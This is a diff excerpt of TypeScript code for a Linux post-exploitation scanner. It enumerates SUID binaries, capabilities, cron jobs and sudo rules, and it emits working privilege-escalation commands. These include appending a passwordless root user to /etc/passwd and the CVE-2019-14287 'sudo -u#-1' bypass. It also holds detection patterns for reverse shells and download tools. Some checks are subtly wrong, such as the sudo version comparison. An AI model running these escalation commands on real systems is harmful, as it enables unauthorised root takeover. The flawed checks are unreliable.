+   728→        const gidOutput = this.execCommand('id -g').output;
+   729→        groupId = parseInt(gidOutput, 10) || -1;
+   730→      } catch { /* ignore */ }
+   731→
+   732→      const groupsOutput = this.execCommand('groups').output || '';
+   733→      const groups = groupsOutput.split(':').pop()?.split(' ').filter(g => g) || [];
+   734→      
+   735→      const uptime = this.execCommand('uptime').output || 'unknown';
+   736→
+   737→      return {
+   738→        hostname,
+   739→        kernel,
+   740→        os,
+   741→        arch,
+   742→        currentUser,
+   743→        userId,
+   744→        groupId,
+   745→        groups,
+   746→        uptime
+   747→      };
+   748→    } catch {
+   749→      return {
+   750→        hostname: 'unknown',
+   751→        kernel: 'unknown',
+   752→        os: 'unknown',
+   753→        arch: 'unknown',
+   754→        currentUser: 'unknown',
+   755→        userId: -1,
+   756→        groupId: -1,
+   757→        groups: [],
+   758→        uptime: 'unknown'
+   759→      };
+   760→    }
+   761→  }
+   762→
+   763→  /**
+   764→   * Creates a new post-exploitation scan session
+   765→   */
+   766→  createScan(target?: string): ApiResponse {
+   767→    try {
+   768→      const scanId = this.generateId();
+   769→      
+   770→      const scan: PostExploitScan = {
+   771→        id: scanId,
+   772→        target,
+   773→        status: 'idle',
+   774→        checks: [],
+   775→        summary: {
+   776→          total: 0,
+   777→          critical: 0,
+   778→          high: 0,
+   779→          medium: 0,
+   780→          low: 0,
+   781→          info: 0,
+   782→          findings: 0,
+   783→          riskScore: 0
+   784→        },
+   785→        generatedCommands: []
+   786→      };
+   787→
+   788→      this.scans.set(scanId, scan);
+   789→
+   790→      return {
+   791→        success: true,
+   792→        data: { scanId, target },
+   793→        timestamp: new Date()
+   794→      };
+   795→    } catch (error) {
+   796→      return {
+   797→        success: false,
+   798→        error: error instanceof Error ? error.message : 'Failed to create scan',
+   799→        timestamp: new Date()
+   800→      };
+   801→    }
+   802→  }
+   803→
+   804→  /**
+   805→   * Runs a comprehensive post-exploitation scan with real system commands
+   806→   */
+   807→  async runScan(scanId: string): Promise<ApiResponse> {
+   808→    const scan = this.scans.get(scanId);
+   809→
+   810→    if (!scan) {
+   811→      return { success: false, error: 'Scan not found', timestamp: new Date() };
+   812→    }
+   813→
+   814→    if (scan.status === 'running') {
+   815→      return { success: false, error: 'Scan already running', timestamp: new Date() };
+   816→    }
+   817→
+   818→    scan.status = 'running';
+   819→    scan.startTime = new Date();
+   820→
+   821→    try {
+   822→      // Gather system information first
+   823→      scan.systemInfo = this.gatherSystemInfo();
+   824→
+   825→      // Run all checks with real system commands
+   826→      const checks = await this.runAllChecks();
+   827→      scan.checks = checks;
+   828→
+   829→      // Calculate summary with risk scoring
+   830→      scan.summary = this.calculateSummary(checks);
+   831→
+   832→      // Generate exploitation commands based on findings
+   833→      scan.generatedCommands = this.generateCommands(checks);
+   834→
+   835→      scan.status = 'completed';
+   836→      scan.endTime = new Date();
+   837→
+   838→      return {
+   839→        success: true,
+   840→        data: {
+   841→          ...scan,
+   842→          duration: scan.endTime.getTime() - scan.startTime.getTime()
+   843→        },
+   844→        timestamp: new Date()
+   845→      };
+   846→    } catch (error) {
+   847→      scan.status = 'error';
+   848→      scan.endTime = new Date();
+   849→
+   850→      return {
+   851→        success: false,
+   852→        error: error instanceof Error ? error.message : 'Scan failed',
+   853→        timestamp: new Date()
+   854→      };
+   855→    }
+   856→  }
+   857→
+   858→  /**
+   859→   * Gets scan results
+   860→   */
+   861→  getScanStatus(scanId: string): ApiResponse {
+   862→    const scan = this.scans.get(scanId);
+   863→
+   864→    if (!scan) {
+   865→      return { success: false, error: 'Scan not found', timestamp: new Date() };
+   866→    }
+   867→
+   868→    return {
+   869→      success: true,
+   870→      data: scan,
+   871→      timestamp: new Date()
+   872→    };
+   873→  }
+   874→
+   875→  /**
+   876→   * Lists all scans
+   877→   */
+   878→  listScans(): ApiResponse {
+   879→    const scans = Array.from(this.scans.values()).map(s => ({
+   880→      id: s.id,
+   881→      target: s.target,
+   882→      status: s.status,
+   883→      findingsCount: s.summary.findings,
+   884→      criticalCount: s.summary.critical,
+   885→      highCount: s.summary.high,
+   886→      riskScore: s.summary.riskScore,
+   887→      startTime: s.startTime,
+   888→      endTime: s.endTime
+   889→    }));
+   890→
+   891→    return {
+   892→      success: true,
+   893→      data: { scans, count: scans.length },
+   894→      timestamp: new Date()
+   895→    };
+   896→  }
+   897→
+   898→  /**
+   899→   * Deletes a scan
+   900→   */
+   901→  deleteScan(scanId: string): ApiResponse {
+   902→    if (!this.scans.has(scanId)) {
+   903→      return { success: false, error: 'Scan not found', timestamp: new Date() };
+   904→    }
+   905→
+   906→    this.scans.delete(scanId);
+   907→    return { success: true, data: { deleted: true }, timestamp: new Date() };
+   908→  }
+   909→
+   910→  /**
+   911→   * Gets available check categories
+   912→   */
+   913→  getCategories(): ApiResponse {
+   914→    return {
+   915→      success: true,
+   916→      data: {
+   917→        categories: [
+   918→          { id: 'suid', name: 'SUID/SGID Binaries', description: 'Find exploitable SUID binaries with GTFOBins integration', checkCount: 2 },
+   919→          { id: 'capabilities', name: 'Linux Capabilities', description: 'Find capable binaries that can be exploited', checkCount: 1 },
+   920→          { id: 'permissions', name: 'File Permissions', description: 'Find misconfigured file permissions', checkCount: 3 },
+   921→          { id: 'cron', name: 'Cron Jobs & Tasks', description: 'Analyze scheduled tasks for hijacking', checkCount: 1 },
+   922→          { id: 'sudo', name: 'Sudo Configuration', description: 'Enumerate sudo rules and CVE checks', checkCount: 2 },
+   923→          { id: 'kernel', name: 'Kernel Exploits', description: 'Check for known kernel vulnerabilities', checkCount: 1 },
+   924→          { id: 'services', name: 'Running Services', description: 'Detect services running as root', checkCount: 1 },
+   925→          { id: 'docker', name: 'Docker Security', description: 'Container escape vectors assessment', checkCount: 1 },
+   926→          { id: 'ssh', name: 'SSH Keys', description: 'Discover and analyze SSH keys', checkCount: 1 },
+   927→          { id: 'environment', name: 'Environment Variables', description: 'Find credentials in environment', checkCount: 1 },
+   928→          { id: 'history', name: 'History Files', description: 'Analyze command history for secrets', checkCount: 1 },
+   929→          { id: 'network', name: 'Network Information', description: 'Network configuration and interfaces', checkCount: 1 },
+   930→          { id: 'storage', name: 'Storage & Mounts', description: 'Mounted filesystems and NFS analysis', checkCount: 1 },
+   931→          { id: 'processes', name: 'Process Information', description: 'Running processes with credential inspection', checkCount: 1 },
+   932→          { id: 'users', name: 'User Information', description: 'User account and password policy audit', checkCount: 1 },
+   933→          { id: 'nfs', name: 'NFS Exports', description: 'NFS share and no_root_squash detection', checkCount: 1 },
+   934→          { id: 'passwords', name: 'Password Policies', description: 'Password complexity and aging policies', checkCount: 1 }
+   935→        ]
+   936→      },
+   937→      timestamp: new Date()
+   938→    };
+   939→  }
+   940→
+   941→  /**
+   942→   * Gets kernel exploits database
+   943→   */
+   944→  getKernelExploits(): ApiResponse {
+   945→    return {
+   946→      success: true,
+   947→      data: {
+   948→        exploits: KERNEL_EXPLOITS,
+   949→        count: KERNEL_EXPLOITS.length
+   950→      },
+   951→      timestamp: new Date()
+   952→    };
+   953→  }
+   954→
+   955→  /**
+   956→   * Gets SUID/GTFOBins database
+   957→   */
+   958→  getSuidDatabase(): ApiResponse {
+   959→    return {
+   960→      success: true,
+   961→      data: {
+   962→        binaries: Object.entries(GTFOBINS_DB).map(([binary, info]) => ({
+   963→          binary,
+   964→          ...info
+   965→        })),
+   966→        count: Object.keys(GTFOBINS_DB).length
+   967→      },
+   968→      timestamp: new Date()
+   969→    };
+   970→  }
+   971→
+   972→  /**
+   973→   * Gets capabilities database
+   974→   */
+   975→  getCapabilitiesDatabase(): ApiResponse {
+   976→    return {
+   977→      success: true,
+   978→      data: {
+   979→        capabilities: CAPABLE_BINARIES,
+   980→        count: CAPABLE_BINARIES.length
+   981→      },
+   982→      timestamp: new Date()
+   983→    };
+   984→  }
+   985→
+   986→  // =========================================================================
+   987→  // Check Implementation Methods - REAL SYSTEM COMMAND EXECUTION
+   988→  // =========================================================================
+   989→
+   990→  /**
+   991→   * Runs all privilege escalation checks using real system commands
+   992→   */
+   993→  private async runAllChecks(): Promise<PrivilegeEscalationCheck[]> {
+   994→    const checks: PrivilegeEscalationCheck[] = [];
+   995→
+   996→    console.log('[Post-Exploit] Starting comprehensive system analysis...');
+   997→    
+   998→    // Run each check category with real system commands
+   999→    checks.push(...this.checkSUIDBinaries());
+  1000→    checks.push(...this.checkCapabilities());
+  1001→    checks.push(...this.checkWritableFiles());
+  1002→    checks.push(...this.checkCronJobs());
+  1003→    checks.push(...this.checkSudoRules());
+  1004→    checks.push(...this.checkKernelVersion());
+  1005→    checks.push(...this.checkRunningServices());
+  1006→    checks.push(...this.checkDockerSecurity());
+  1007→    checks.push(...this.checkSSHKeys());
+  1008→    checks.push(...this.checkEnvironmentVariables());
+  1009→    checks.push(...this.checkHistoryFiles());
+  1010→    checks.push(...this.checkWritableDirectories());
+  1011→    checks.push(...this.checkWorldWritableRootFiles());
+  1012→    checks.push(...this.checkNetworkInfo());
+  1013→    checks.push(...this.checkUserInformation());
+  1014→    checks.push(...this.checkNFSExports());
+  1015→    checks.push(...this.checkPasswordPolicy());
+  1016→    checks.push(...this.checkProcessCredentials());
+  1017→
+  1018→    console.log(`[Post-Exploit] Completed ${checks.length} checks`);
+  1019→    
+  1020→    return checks;
+  1021→  }
+  1022→
+  1023→  /**
+  1024→   * Checks for SUID/SGID binaries using REAL find command
+  1025→   */
+  1026→  private checkSUIDBinaries(): PrivilegeEscalationCheck[] {
+  1027→    const checks: PrivilegeEscalationCheck[] = [];
+  1028→    
+  1029→    // Execute REAL find command for SUID binaries
+  1030→    const suidResult = this.execCommand('find / -perm -4000 -type f 2>/dev/null');
+  1031→    const sgidResult = this.execCommand('find / -perm -2000 -type f 2>/dev/null');
+  1032→
+  1033→    const suidBinaries = suidResult.output.split('\n').filter(b => b.trim()) || [];
+  1034→    const sgidBinaries = sgidResult.output.split('\n').filter(b => b.trim()) || [];
+  1035→
+  1036→    // Cross-reference with GTFOBins database for exploitable binaries
+  1037→    const exploitableFound = suidBinaries.filter(b => 
+  1038→      GTFOBINS_DB.hasOwnProperty(b)
+  1039→    );
+  1040→
+  1041→    const exploitableDetails = exploitableFound.map(b => ({
+  1042→      binary: b,
+  1043→      exploit: GTFOBINS_DB[b]?.suid[0] || 'Unknown exploit',
+  1044→      description: GTFOBINS_DB[b]?.description,
+  1045→      cve: GTFOBINS_DB[b]?.cve,
+  1046→      additionalCommands: GTFOBINS_DB[b]?.suid.slice(1)
+  1047→    }));
+  1048→
+  1049→    // Calculate risk score based on exploitable binaries found
+  1050→    const riskScore = Math.min(100, exploitableFound.length * 20 + (suidBinaries.length > 10 ? 30 : 0));
+  1051→
+  1052→    checks.push({
+  1053→      id: 'suid-binaries',
+  1054→      name: 'SUID Binary Discovery (Real Scan)',
+  1055→      description: 'Find all SUID executables using real find command, cross-referenced with GTFOBins',
+  1056→      severity: exploitableFound.length > 0 ? 'critical' : (suidBinaries.length > 0 ? 'medium' : 'info'),
+  1057→      category: 'suid',
+  1058→      command: 'find / -perm -4000 -type f 2>/dev/null',
+  1059→      result: suidBinaries.join('\n') || 'None found',
+  1060→      found: suidBinaries.length > 0,
+  1061→      details: {
+  1062→        totalSUID: suidBinaries.length,
+  1063→        binaries: suidBinaries,
+  1064→        exploitable: exploitableDetails,
+  1065→        executionTimeMs: suidResult.executionTimeMs
+  1066→      },
+  1067→      remediation: 'Remove unnecessary SUID bits: chmod u-s <binary>. Review each SUID binary against GTFOBins.',
+  1068→      references: ['https://gtfobins.github.io/', 'https://book.hacktricks.xyz/linux-hardening/privilege-escalation#suid'],
+  1069→      riskScore,
+  1070→      executionTimeMs: suidResult.executionTimeMs
+  1071→    });
+  1072→
+  1073→    checks.push({
+  1074→      id: 'sgid-binaries',
+  1075→      name: 'SGID Binary Discovery (Real Scan)',
+  1076→      description: 'Find all SGID executables using real find command',
+  1077→      severity: sgidBinaries.length > 15 ? 'medium' : (sgidBinaries.length > 0 ? 'low' : 'info'),
+  1078→      category: 'suid',
+  1079→      command: 'find / -perm -2000 -type f 2>/dev/null',
+  1080→      result: sgidBinaries.join('\n') || 'None found',
+  1081→      found: sgidBinaries.length > 0,
+  1082→      details: {
+  1083→        totalSGID: sgidBinaries.length,
+  1084→        binaries: sgidBinaries
+  1085→      },
+  1086→      remediation: 'Remove unnecessary SGID bits: chmod g-s <binary>',
+  1087→      riskScore: sgidBinaries.length > 15 ? 40 : (sgidBinaries.length > 0 ? 15 : 0),
+  1088→      executionTimeMs: sgidResult.executionTimeMs
+  1089→    });
+  1090→
+  1091→    return checks;
+  1092→  }
+  1093→
+  1094→  /**
+  1095→   * Checks for Linux capabilities using REAL getcap command
+  1096→   */
+  1097→  private checkCapabilities(): PrivilegeEscalationCheck[] {
+  1098→    const checks: PrivilegeEscalationCheck[] = [];
+  1099→
+  1100→    // Execute REAL getcap command
+  1101→    const capResult = this.execCommand('getcap -r / 2>/dev/null || echo "getcap not available"');
+  1102→
+  1103→    const hasCapabilities = capResult.output !== '' && !capResult.output.includes('not available');
+  1104→    const capLines = hasCapabilities ? capResult.output.split('\n').filter(l => l.trim()) : [];
+  1105→
+  1106→    // Parse capabilities and cross-reference with dangerous capabilities
+  1107→    const parsedCaps: Array<{file: string; capabilities: string[]; dangerous: typeof CAPABLE_BINARIES}> = [];
+  1108→    
+  1109→    for (const line of capLines) {
+  1110→      const match = line.match(/^(.+?)\s+([\w\s]+)$/);
+  1111→      if (match) {
+  1112→        const file = match[1].trim();
+  1113→        const capsStr = match[2].trim();
+  1114→        const caps = capsStr.split(',').map(c => c.trim()).filter(c => c.startsWith('cap_'));
+  1115→        
+  1116→        const dangerous = CAPABLE_BINARIES.filter(cb =>
+  1117→          caps.some(c => c.replace('cap_', '').toUpperCase() === cb.capability.replace('CAP_', ''))
+  1118→        );
+  1119→        
+  1120→        parsedCaps.push({ file, capabilities: caps, dangerous });
+  1121→      }
+  1122→    }
+  1123→
+  1124→    const hasDangerousCaps = parsedCaps.some(p => p.dangerous.length > 0);
+  1125→    const riskScore = hasDangerousCaps ? 85 : (hasCapabilities ? 50 : 0);
+  1126→
+  1127→    checks.push({
+  1128→      id: 'linux-capabilities',
+  1129→      name: 'Linux Capabilities Discovery (Real Scan)',
+  1130→      description: 'Find binaries with elevated Linux capabilities using real getcap command',
+  1131→      severity: hasDangerousCaps ? 'critical' : (hasCapabilities ? 'high' : 'info'),
+  1132→      category: 'capabilities',
+  1133→      command: 'getcap -r / 2>/dev/null',
+  1134→      result: capResult.output || 'No capabilities found or getcap not installed',
+  1135→      found: hasCapabilities,
+  1136→      details: {
+  1137→        capabilities: parsedCaps,
+  1138→        dangerousCapabilities: parsedCaps.filter(p => p.dangerous.length > 0).map(p => ({
+  1139→          file: p.file,
+  1140→          capabilities: p.capabilities,
+  1141→          exploitationVectors: p.dangerous.map(d => ({
+  1142→            capability: d.capability,
+  1143→            exploitation: d.exploitation,
+  1144→            exploitCommand: d.exploitCommand
+  1145→          }))
+  1146→        })),
+  1147→        executionTimeMs: capResult.executionTimeMs
+  1148→      },
+  1149→      remediation: 'Remove unnecessary capabilities: setcap -r <binary>. Audit all capability assignments.',
+  1150→      references: ['https://man7.org/linux/man-pages/man7/capabilities..html'],
+  1151→      riskScore,
+  1152→      executionTimeMs: capResult.executionTimeMs
+  1153→    });
+  1154→
+  1155→    return checks;
+  1156→  }
+  1157→
+  1158→  /**
+  1159→   * Checks for writable sensitive files using REAL stat commands
+  1160→   */
+  1161→  private checkWritableFiles(): PrivilegeEscalationCheck[] {
+  1162→    const checks: PrivilegeEscalationCheck[] = [];
+  1163→
+  1164→    // Check /etc/shadow using REAL ls command
+  1165→    const shadowResult = this.execCommand('ls -la /etc/shadow 2>&1');
+  1166→    const shadowWritable = /-rw.-w-|-rw..w-|-rwxrwxrwx/.test(shadowResult.output) || 
+  1167→                           shadowResult.output.includes('No such file');
+  1168→
+  1169→    // Check /etc/passwd using REAL ls command
+  1170→    const passwdResult = this.execCommand('ls -la /etc/passwd 2>&1');
+  1171→    const passwdWritable = /-rw.-w-|-rw..w-|-rwxrwxrwx/.test(passwdResult.output);
+  1172→
+  1173→    // Check other sensitive files
+  1174→    const sensitiveFiles = [
+  1175→      '/etc/shadow',
+  1176→      '/etc/passwd',
+  1177→      '/etc/sudoers',
+  1178→      '/etc/sudoers.d/*',
+  1179→      '/etc/pam.d/common-password',
+  1180→      '/etc/ssh/sshd_config',
+  1181→      '/root/.ssh/id_rsa',
+  1182→      '/root/.ssh/authorized_keys'
+  1183→    ];
+  1184→
+  1185→    const writableSensitiveFiles: string[] = [];
+  1186→    for (const file of sensitiveFiles) {
+  1187→      if (file.includes('*')) continue; // Skip globs
+  1188→      const result = this.execCommand(`test -w "${file}" && echo "WRITABLE" || echo "NOT_WRITABLE" 2>/dev/null`);
+  1189→      if (result.output === 'WRITABLE') {
+  1190→        writableSensitiveFiles.push(file);
+  1191→      }
+  1192→    }
+  1193→
+  1194→    const riskScore = (shadowWritable ? 100 : 0) + (passwdWritable ? 90 : 0) + (writableSensitiveFiles.length * 25);
+  1195→
+  1196→    checks.push({
+  1197→      id: 'shadow-writable',
+  1198→      name: '/etc/shadow Writable Check (Real)',
+  1199→      description: 'Real permission check on /etc/shadow using ls -la',
+  1200→      severity: shadowWritable ? 'critical' : 'info',
+  1201→      category: 'permissions',
+  1202→      command: 'ls -la /etc/shadow',
+  1203→      result: shadowResult.output,
+  1204→      found: shadowWritable,
+  1205→      details: {
+  1206→        isWritable: shadowWritable,
+  1207→        evidence: shadowResult.output
+  1208→      },
+  1209→      remediation: 'Fix permissions: chmod 640 /etc/shadow; chown root:shadow /etc/shadow',
+  1210→      riskScore: shadowWritable ? 100 : 0,
+  1211→      executionTimeMs: shadowResult.executionTimeMs
+  1212→    });
+  1213→
+  1214→    checks.push({
+  1215→      id: 'passwd-writable',
+  1216→      name: '/etc/passwd Writable Check (Real)',
+  1217→      description: 'Real permission check on /etc/passwd',
+  1218→      severity: passwdWritable ? 'critical' : 'info',
+  1219→      category: 'permissions',
+  1220→      command: 'ls -la /etc/passwd',
+  1221→      result: passwdResult.output,
+  1222→      found: passwdWritable,
+  1223→      details: {
+  1224→        isWritable: passwdWritable,
+  1225→        evidence: passwdResult.output
+  1226→      },
+  1227→      remediation: 'Fix permissions: chmod 644 /etc/passwd; chown root:root /etc/passwd',
+  1228→      riskScore: passwdWritable ? 90 : 0,
+  1229→      executionTimeMs: passwdResult.executionTimeMs
+  1230→    });
+  1231→
+  1232→    // Generate exploitation vector if /etc/passwd is writable
+  1233→    if (passwdWritable) {
+  1234→      checks.push({
+  1235→        id: 'passwd-exploit-vector',
+  1236→        name: '/etc/passwd Exploitation Vector',
+  1237→        description: 'Generate working exploit command for writable /etc/passwd',
+  1238→        severity: 'critical',
+  1239→        category: 'permissions',
+  1240→        command: "echo 'hacker::0:0:Hacker:/root:/bin/bash' >> /etc/passwd && su hacker",
+  1241→        result: 'Can add root user without password',
+  1242→        found: true,
+  1243→        details: {
+  1244→          exploitation: 'Append a new root user entry to /etc/passwd',
+  1245→          commandToRun: "echo 'hacker::0:0:Hacker:/root:/bin/bash' >> /etc/passwd && su hacker",
+  1246→          alternative: "openssl passwd -1 password && echo 'hacker:<hash>:0:0:Hacker:/root:/bin/bash' >> /etc/passwd"
+  1247→        },
+  1248→        remediation: 'IMMEDIATELY fix /etc/passwd permissions!',
+  1249→        riskScore: 100
+  1250→      });
+  1251→    }
+  1252→
+  1253→    if (writableSensitiveFiles.length > 0) {
+  1254→      checks.push({
+  1255→        id: 'other-sensitive-writable',
+  1256→        name: 'Other Writable Sensitive Files',
+  1257→        description: 'Additional sensitive files with write permissions detected',
+  1258→        severity: 'high',
+  1259→        category: 'permissions',
+  1260→        command: `for f in ${sensitiveFiles.join(' ')}; do test -w "$f" 2>/dev/null && echo "$f"; done`,
+  1261→        result: writableSensitiveFiles.join('\n'),
+  1262→        found: true,
+  1263→        details: { writableFiles: writableSensitiveFiles },
+  1264→        remediation: 'Review and fix permissions on these sensitive files immediately',
+  1265→        riskScore: Math.min(95, writableSensitiveFiles.length * 25)
+  1266→      });
+  1267→    }
+  1268→
+  1269→    return checks;
+  1270→  }
+  1271→
+  1272→  /**
+  1273→   * Analyzes cron jobs using REAL crontab and ls commands
+  1274→   */
+  1275→  private checkCronJobs(): PrivilegeEscalationCheck[] {
+  1276→    const checks: PrivilegeEscalationCheck[] = [];
+  1277→
+  1278→    // List cron directories using REAL ls command
+  1279→    const cronDirsResult = this.execCommand(
+  1280→      'ls -la /etc/cron* /var/spool/cron/ /var/spool/cron/crontabs/ 2>/dev/null'
+  1281→    );
+  1282→    
+  1283→    // Get current user's crontab using REAL crontab command
+  1284→    const crontabResult = this.execCommand('crontab -l 2>&1');
+  1285→    
+  1286→    // Get system crontab content
+  1287→    const systemCrontabResult = this.execCommand('cat /etc/crontab 2>/dev/null');
+  1288→    
+  1289→    // List cron.d contents
+  1290→    const cronDResult = this.execCommand('ls -la /etc/cron.d/ 2>/dev/null && cat /etc/cron.d/* 2>/dev/null');
+  1291→
+  1292→    // Check for writable cron directories
+  1293→    const writableCheck = this.execCommand(
+  1294→      'find /etc/cron* /var/spool/cron* -writable 2>/dev/null | head -20'
+  1295→    );
+  1296→    const writableLocations = writableCheck.output.split('\n').filter(l => l.trim());
+  1297→
+  1298→    // Parse cron jobs for interesting patterns
+  1299→    const allCronContent = `${crontabResult.output}\n${systemCrontabResult.output}\n${cronDResult.output}`;
+  1300→    const interestingPatterns = [
+  1301→      { pattern: /root/i, desc: 'Runs as root' },
+  1302→      { pattern: /(curl|wget|nc|bash|sh|python|perl)/i, desc: 'Script execution' },
+  1303→      { pattern: /(\>\s*\/dev\/tcp|\|.*sh|&&.*sh)/i, desc: 'Potential reverse shell' },
+  1304→      { pattern: /chmod|chown|passwd/i, desc: 'Permission modification' },
+  1305→      { pattern: /777|world.writable/i, desc: 'Insecure permissions' }
+  1306→    ];
+  1307→
+  1308→    const interestingJobs: Array<{line: string; reason: string}> = [];
+  1309→    for (const line of allCronContent.split('\n')) {
+  1310→      if (line.startsWith('#') || !line.trim()) continue;
+  1311→      for (const ip of interestingPatterns) {
+  1312→        if (ip.pattern.test(line)) {
+  1313→          interestingJobs.push({ line: line.trim().substring(0, 200), reason: ip.desc });
+  1314→          break;
+  1315→        }
+  1316→      }
+  1317→    }
+  1318→
+  1319→    const riskScore = writableLocations.length > 0 ? 90 : (interestingJobs.length > 0 ? 60 : 20);
+  1320→
+  1321→    checks.push({
+  1322→      id: 'cron-jobs-analysis',
+  1323→      name: 'Cron Jobs Analysis (Real Enumeration)',
+  1324→      description: 'Real cron job enumeration using crontab -l, cat /etc/crontab, and permission checks',
+  1325→      severity: writableLocations.length > 0 ? 'critical' : (interestingJobs.length > 0 ? 'high' : 'medium'),
+  1326→      category: 'cron',
+  1327→      command: 'crontab -l 2>&1; cat /etc/crontab 2>/dev/null; ls -la /etc/cron.d/ 2>/dev/null; find /etc/cron* -writable 2>/dev/null',
+  1328→      result: `Writable locations: ${writableLocations.join(', ') || 'None'}\nCurrent crontab: ${crontabResult.output.substring(0, 500)}\nInteresting jobs: ${interestingJobs.length}`,
+  1329→      found: writableLocations.length > 0 || interestingJobs.length > 0,
+  1330→      details: {
+  1331→        writableLocations,
+  1332→        currentCrontab: crontabResult.output,
+  1333→        systemCrontab: systemCrontabResult.output.substring(0, 1000),
+  1334→        cronDContents: cronDResult.output.substring(0, 1000),
+  1335→        interestingJobs: interestingJobs.slice(0, 20)
+  1336→      },
+  1337→      remediation: writableLocations.length > 0 
+  1338→        ? 'CRITICAL: Fix writable cron directories immediately!'
+  1339→        : 'Ensure cron jobs run with minimal privileges. Avoid hardcoded credentials.',
+  1340→      references: ['https://book.hacktricks.xyz/linux-hardening/privilege-escalation#cron-jobs'],
+  1341→      riskScore,
+  1342→      executionTimeMs: cronDirsResult.executionTimeMs + crontabResult.executionTimeMs
+  1343→    });
+  1344→
+  1345→    return checks;
+  1346→  }
+  1347→
+  1348→  /**
+  1349→   * Enumerates sudo rules using REAL sudo -l command
+  1350→   */
+  1351→  private checkSudoRules(): PrivilegeEscalationCheck[] {
+  1352→    const checks: PrivilegeEscalationCheck[] = [];
+  1353→
+  1354→    // Execute REAL sudo -l command
+  1355→    const sudoResult = this.execCommand('sudo -l 2>&1', { timeout: 15000 });
+  1356→
+  1357→    const hasPasswordlessSudo = /\(ALL\s*:\s*ALL\)\s*NOPASSWD:/.test(sudoResult.output);
+  1358→    const hasAllSudo = /\(ALL\s*:\s*ALL\)\s*ALL/.test(sudoResult.output) || 
+  1359→                       /\(ALL\)\s*ALL/.test(sudoResult.output);
+  1360→    const canRunSudo = !/may not run sudo/.test(sudoResult.output);
+  1361→
+  1362→    // Check for specific dangerous sudo rules
+  1363→    const dangerousPatterns = [
+  1364→      { pattern: /\(ALL\s*:\s*ALL\)\s*NOPASSWD:\s*ALL/, desc: 'Full passwordless sudo', severity: 'critical' as const },
+  1365→      { pattern: /\(root\)\s*NOPASSWD:/, desc: 'Passwordless root commands', severity: 'critical' as const },
+  1366→      { pattern: /\/bin\/(ba)?sh/, desc: 'Can run shell as root', severity: 'critical' as const },
+  1367→      { pattern: /\/usr\/bin\/(python|perl|ruby|lua|php)/, desc: 'Can run scripting language as root', severity: 'high' as const },
+  1368→      { pattern: /\/usr\/bin\/(find|vim|nano|less|more|vi)/, desc: 'Can run exploitable editor as root', severity: 'high' as const },
+  1369→      { pattern: /\/usr\/bin\/(awk|sed|env)/, desc: 'Can run text processing tools as root', severity: 'high' as const },
+  1370→      { pattern: /\/usr\/sbin\/tcpdump/, desc: 'Can run tcpdump as root (CVE-2017-11552)', severity: 'medium' as const, cve: 'CVE-2017-11552' },
+  1371→      { pattern: /\/usr\/bin\/(wget|curl)/, desc: 'Can run download tools as root', severity: 'medium' as const },
+  1372→      { pattern: /\/usr\/bin\/(man|pager)/, desc: 'Can run man/pager (can execute)', severity: 'medium' as const },
+  1373→      { pattern: /\/bin\/(cat|head|tail|sort|uniq)/, desc: 'Can read files as root', severity: 'medium' as const },
+  1374→      { pattern: /\/usr\/bin\/(cp|mv|tar|zip)/, desc: 'Can manipulate files as root', severity: 'medium' as const },
+  1375→      { pattern: /\/usr\/bin\/(chmod|chown|chgrp)/, desc: 'Can modify permissions as root', severity: 'high' as const },
+  1376→      { pattern: /\/usr\/bin\/(mount|umount)/, desc: 'Can mount/unmount as root', severity: 'high' as const },
+  1377→      { pattern: /\/usr\/bin\/(git|make|gcc|cc)/, desc: 'Can run development tools as root', severity: 'medium' as const },
+  1378→      { pattern: /\/usr\/bin\/(docker|nmap|iptables)/, desc: 'Can run admin tools as root', severity: 'high' as const }
+  1379→    ];
+  1380→
+  1381→    const matchedPatterns = dangerousPatterns
+  1382→      .filter(dp => dp.pattern.test(sudoResult.output))
+  1383→      .map(dp => ({ ...dp }));
+  1384→
+  1385→    // Calculate risk score
+  1386→    let riskScore = 0;
+  1387→    if (hasPasswordlessSudo) riskScore += 50;
+  1388→    if (hasAllSudo) riskScore += 30;
+  1389→    matchedPatterns.forEach(mp => {
+  1390→      if (mp.severity === 'critical') riskScore += 20;
+  1391→      else if (mp.severity === 'high') riskScore += 10;
+  1392→    });
+  1393→    riskScore = Math.min(100, riskScore);
+  1394→
+  1395→    checks.push({
+  1396→      id: 'sudo-rules',
+  1397→      name: 'Sudo Rules Enumeration (Real)',
+  1398→      description: 'Real sudo rule enumeration using sudo -l with CVE detection',
+  1399→      severity: hasPasswordlessSudo ? 'critical' : (hasAllSudo ? 'high' : (matchedPatterns.length > 0 ? 'high' : (canRunSudo ? 'low' : 'info'))),
+  1400→      category: 'sudo',
+  1401→      command: 'sudo -l',
+  1402→      result: sudoResult.output,
+  1403→      found: canRunSudo,
+  1404→      details: {
+  1405→        hasPasswordlessSudo,
+  1406→        hasAllSudo,
+  1407→        canRunSudo,
+  1408→        fullOutput: sudoResult.output,
+  1409→        dangerousMatches: matchedPatterns,
+  1410→        sudoVersion: this.execCommand('sudo --version 2>/dev/null | head -1').output
+  1411→      },
+  1412→      remediation: hasPasswordlessSudo 
+  1413→        ? 'CRITICAL: Remove NOPASSWD from sudoers immediately!' 
+  1414→        : 'Follow principle of least privilege. Only grant necessary sudo access.',
+  1415→      references: ['https://book.hacktricks.xyz/linux-hardening/privilege-escalation#sudo-privileges', 'https://www.sudo.ws/security/'],
+  1416→      riskScore,
+  1417→      executionTimeMs: sudoResult.executionTimeMs
+  1418→    });
+  1419→
+  1420→    // CVE-2019-14287 check
+  1421→    if (canRunSudo) {
+  1422→      const sudoVersion = this.execCommand('sudo --version 2>/dev/null | head -1').output;
+  1423→      const versionMatch = sudoVersion.match(/(\d+\.\d+\.\d+)/);
+  1424→      
+  1425→      checks.push({
+  1426→        id: 'cve-2019-14287',
+  1427→        name: 'Sudo UID Bypass (CVE-2019-14287)',
+  1428→        description: 'Check vulnerability in sudo that allows running commands as root with -u#-1',
+  1429→        severity: 'high',
+  1430→        category: 'sudo',
+  1431→        command: 'sudo -u#-1 -i',
+  1432→        result: 'Test command: sudo -u#-1 -i',
+  1433→        found: false, // Needs manual verification
+  1434→        details: {
+  1435→          cve: 'CVE-2019-14287',
+  1436→          affectedVersions: 'sudo before 1.8.28',
+  1437→          currentVersion: versionMatch?.[1] || 'Unknown',
+  1438→          potentiallyVulnerable: versionMatch ? (parseFloat(versionMatch[1]) < 1.28) : null,
+  1439→          exploitation: 'sudo -u#-1 id runs command as root because -1 is treated as 0 (root uid) due to integer overflow',
+  1440→          testCommand: 'sudo -u#-1 whoami'
+  1441→        },
+  1442→        references: ['https://www.sudo.de/security/advisories/minus_1_uid', 'https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2019-14287'],
